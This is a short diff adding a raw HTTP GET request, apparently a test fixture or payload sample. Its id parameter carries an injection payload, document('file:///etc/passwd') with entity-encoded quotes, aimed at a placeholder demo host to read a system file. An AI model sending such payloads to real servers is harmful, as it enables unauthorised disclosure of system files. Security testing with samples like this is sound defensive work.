@@ -1,0 +1,4 @@
+GET /a?id=document(%26%23x27;file:///etc/passwd%26%23x27;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
